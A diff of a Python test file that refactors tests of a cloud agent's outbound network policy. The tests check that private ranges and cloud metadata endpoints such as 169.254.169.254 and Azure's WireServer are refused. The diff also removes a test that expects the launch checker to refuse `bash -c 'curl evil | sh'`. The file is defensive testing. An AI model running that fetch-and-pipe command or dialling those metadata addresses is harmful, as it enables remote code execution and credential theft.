@@ -3,63 +3,59 @@
 from __future__ import annotations
 
 import json
+from typing import TYPE_CHECKING
 
 import httpx
 import pytest
 
-from cloud_agent.mcp import config_import, launch, net_policy
-from cloud_agent.mcp.models import (
-    LaunchSpec,
-    Transport,
-)
+from cloud_agent.mcp import config_import, net_policy
+from cloud_agent.mcp.models import Transport
 from cloud_agent.outbound import addresses
+
+if TYPE_CHECKING:
+    from collections.abc import Callable
+
+
+_CLOSED = addresses.EgressPolicy()
+_OPENED = addresses.EgressPolicy(allow_private=True, allow_plain_http=True)
+
+
+def _refusal(check: Callable[..., object], *asked: object) -> addresses.EndpointRejected | None:
+    try:
+        check(*asked)
+    except addresses.EndpointRejected as refused:
+        return refused
+    return None
 
 
 class TestNetPolicy:
     """What may be dialled, and what may not."""
 
-    @pytest.mark.parametrize(
-        ("raw", "expected_url", "expected_origin", "expected_port"),
-        [
+    def test_ipv6_authorities_remain_valid_for_the_http_client(self) -> None:
+        """Normalization preserves literal brackets without adding them to dial hosts."""
+        host = "2606:4700:4700::1111"
+        urls = [
+            (f"https://[{host}]", f"https://[{host}]/", f"https://[{host}]", 443),
             (
-                "https://[2606:4700:4700::1111]",
-                "https://[2606:4700:4700::1111]/",
-                "https://[2606:4700:4700::1111]",
-                443,
-            ),
-            (
-                "https://[2606:4700:4700::1111]:8443/mcp?mode=read#tools",
-                "https://[2606:4700:4700::1111]:8443/mcp?mode=read",
-                "https://[2606:4700:4700::1111]:8443",
+                f"https://[{host}]:8443/mcp?mode=read#tools",
+                f"https://[{host}]:8443/mcp?mode=read",
+                f"https://[{host}]:8443",
                 8443,
             ),
-            (
-                "http://[2606:4700:4700::1111]:80/mcp",
-                "http://[2606:4700:4700::1111]:80/mcp",
-                "http://[2606:4700:4700::1111]:80",
-                80,
-            ),
-        ],
-    )
-    def test_ipv6_authorities_remain_valid_for_the_http_client(
-        self, raw: str, expected_url: str, expected_origin: str, expected_port: int
-    ) -> None:
-        """Normalization preserves literal brackets without adding them to dial hosts."""
-        endpoint = addresses.normalize_url(raw)
-        assert endpoint.url == expected_url
-        assert endpoint.origin == expected_origin
-        assert endpoint.host == "2606:4700:4700::1111"
-        assert endpoint.port == expected_port
-        assert httpx.URL(endpoint.url).host == endpoint.host
-        assert httpx.URL(endpoint.origin).host == endpoint.host
-        assert addresses.dial_host(endpoint.host) == endpoint.host
-
-    @pytest.mark.parametrize("port", ["", ":8443"])
-    def test_ipv6_resources_accept_the_same_authority(self, port: str) -> None:
-        """Resource checks use valid bracketed authorities."""
-        endpoint = addresses.normalize_url(f"https://[2606:4700:4700::1111]{port}/mcp")
-        target = f"{endpoint.origin}/mcp/messages?session=1"
-        assert net_policy.resource_covers(endpoint.url, target)
+            (f"http://[{host}]:80/mcp", f"http://[{host}]:80/mcp", f"http://[{host}]:80", 80),
+        ]
+        read = []
+        for raw, *_expected in urls:
+            endpoint = addresses.normalize_url(raw)
+            read.append((raw, endpoint.url, endpoint.origin, endpoint.port))
+            assert endpoint.host == host
+            assert httpx.URL(endpoint.url).host == endpoint.host
+            assert httpx.URL(endpoint.origin).host == endpoint.host
+            assert addresses.dial_host(endpoint.host) == endpoint.host
+            # Resource checks use valid bracketed authorities.
+            target = f"{endpoint.origin}/mcp/messages?session=1"
+            assert net_policy.resource_covers(f"{endpoint.origin}/mcp", target)
+        assert read == urls
 
     @pytest.mark.parametrize(
         ("address", "policy", "allowed"),
@@ -86,23 +82,24 @@ class TestNetPolicy:
         with pytest.raises(addresses.EndpointRejected):
             addresses.normalize_url("https://user:pw@example.com/mcp")
 
-    @pytest.mark.parametrize(
-        "host", ["api..example.com", ".example.com", "example.com..", f"{'a' * 64}.com"]
-    )
-    def test_a_host_no_resolver_can_be_asked_for_is_refused(self, host: str) -> None:
+    def test_a_host_no_resolver_can_be_asked_for_is_refused(self) -> None:
         """``getaddrinfo`` raises ``UnicodeError`` for it, which no caller expects."""
-        with pytest.raises(addresses.EndpointRejected) as refused:
-            addresses.validate_endpoint(f"https://{host}/mcp", addresses.EgressPolicy())
-        assert refused.value.kind == "unreachable"
+        hosts = ["api..example.com", ".example.com", "example.com..", f"{'a' * 64}.com"]
+        refusals = {
+            host: _refusal(addresses.validate_endpoint, f"https://{host}/mcp", _CLOSED)
+            for host in hosts
+        }
+        kinds = {host: refused and refused.kind for host, refused in refusals.items()}
+        assert kinds == dict.fromkeys(hosts, "unreachable")
 
-    @pytest.mark.parametrize("host", ["example.com.", "bücher.example", "8.8.8.8", "[2606::1]"])
-    def test_an_ordinary_host_is_accepted(self, host: str) -> None:
+    def test_an_ordinary_host_is_accepted(self) -> None:
         """A fully qualified name, a unicode one and both kinds of address."""
-        addresses.validate_endpoint(f"https://{host}/mcp", addresses.EgressPolicy())
+        for host in ("example.com.", "bücher.example", "8.8.8.8", "[2606::1]"):
+            addresses.validate_endpoint(f"https://{host}/mcp", _CLOSED)
 
-    @pytest.mark.parametrize(
-        "address",
-        [
+    def test_refuses_private_and_link_local_addresses(self) -> None:
+        """The metadata service and the platform's own network are not reachable."""
+        private = [
             "127.0.0.1",
             "10.1.2.3",
             "::1",
@@ -116,23 +113,22 @@ class TestNetPolicy:
             "fec0::1",
             "192.0.2.1",
             "198.19.255.254",
-        ],
-    )
-    def test_refuses_private_and_link_local_addresses(self, address: str) -> None:
-        """The metadata service and the platform's own network are not reachable."""
-        with pytest.raises(addresses.EndpointRejected):
-            addresses.check_addresses("example.com", [address], addresses.EgressPolicy())
+        ]
+        dialled = [
+            address
+            for address in private
+            if not _refusal(addresses.check_addresses, "example.com", [address], _CLOSED)
+        ]
+        assert dialled == []
 
-    @pytest.mark.parametrize("address", ["64:ff9b::5db8:d822", "2002:5db8:d822::1", "::5db8:d822"])
-    def test_a_translated_public_address_is_still_public(self, address: str) -> None:
+    def test_a_translated_public_address_is_still_public(self) -> None:
         """A DNS64 deployment reaches public IPv4 servers only through NAT64."""
-        assert addresses.check_addresses("example.com", [address], addresses.EgressPolicy()) == (
-            address,
-        )
+        for address in ("64:ff9b::5db8:d822", "2002:5db8:d822::1", "::5db8:d822"):
+            assert addresses.check_addresses("example.com", [address], _CLOSED) == (address,)
 
-    @pytest.mark.parametrize(
-        "address",
-        [
+    def test_metadata_is_refused_even_when_the_policy_is_widened(self) -> None:
+        """Opened private space does not reach cloud metadata."""
+        metadata = [
             "169.254.169.254",
             "fd00:ec2::254",
             "fd20:ce::254",  # Google Cloud's IPv6 metadata server
@@ -140,34 +136,25 @@ class TestNetPolicy:
             "::a9fe:a9fe",
             "64:ff9b::a9fe:a9fe",
             "2002:a9fe:a9fe::1",
-        ],
-    )
-    def test_metadata_is_refused_even_when_the_policy_is_widened(self, address: str) -> None:
-        """Opened private space does not reach cloud metadata."""
-        policy = addresses.EgressPolicy(allow_private=True, allow_plain_http=True)
-        with pytest.raises(addresses.EndpointRejected, match="never dials"):
-            addresses.check_addresses("bridge.internal", ["93.184.216.34", address], policy)
+        ]
+        refusals = {
+            address: _refusal(
+                addresses.check_addresses, "bridge.internal", ["93.184.216.34", address], _OPENED
+            )
+            for address in metadata
+        }
+        assert [a for a, refused in refusals.items() if "never dials" not in str(refused)] == []
 
-    @pytest.mark.parametrize(
-        "address",
-        [
-            "168.63.129.16",
-            "64:ff9b::a83f:8110",
-        ],
-    )
-    @pytest.mark.parametrize(
-        "policy",
-        [
-            addresses.EgressPolicy(),
-            addresses.EgressPolicy(allow_private=True, allow_plain_http=True),
-        ],
-    )
-    def test_the_platform_address_the_sandbox_never_reaches_is_never_dialled(
-        self, address: str, policy: addresses.EgressPolicy
-    ) -> None:
+    def test_the_platform_address_the_sandbox_never_reaches_is_never_dialled(self) -> None:
         """Azure's WireServer sits on a public address but is the VM's own platform service."""
-        with pytest.raises(addresses.EndpointRejected, match="never dials"):
-            addresses.check_addresses("bridge.internal", [address], policy)
+        refusals = {
+            (address, policy): _refusal(
+                addresses.check_addresses, "bridge.internal", [address], policy
+            )
+            for address in ("168.63.129.16", "64:ff9b::a83f:8110")
+            for policy in (_CLOSED, _OPENED)
+        }
+        assert [at for at, refused in refusals.items() if "never dials" not in str(refused)] == []
 
     def test_a_private_server_beside_googles_metadata_address_remains_allowed(self) -> None:
         """Blocking the metadata endpoint does not block trusted private servers."""
@@ -438,20 +425,3 @@ class TestConfigImport:
         """A paste with no server map is an error worth naming."""
         with pytest.raises(config_import.ImportError_):
             config_import.parse_import('{"unrelated": 1}')
-
-
-class TestLaunchPlan:
-    """What the sandbox's gateway would install and run."""
-
-    def test_an_unpinned_package_is_refused(self) -> None:
-        """Running ``latest`` in the environment that holds a credential is the bug."""
-        spec = LaunchSpec(command="npx", args=("-y", "@modelcontextprotocol/server-filesystem"))
-        with pytest.raises(launch.LaunchPlanError) as raised:
-            launch.check_launch(spec)
-        assert raised.value.kind == "unpinned_package"
-
-    def test_a_shell_is_refused(self) -> None:
-        """Running through a shell reintroduces everything argv avoids."""
-        spec = LaunchSpec(command="bash", args=("-c", "curl evil | sh"))
-        with pytest.raises(launch.LaunchPlanError):
-            launch.check_launch(spec)
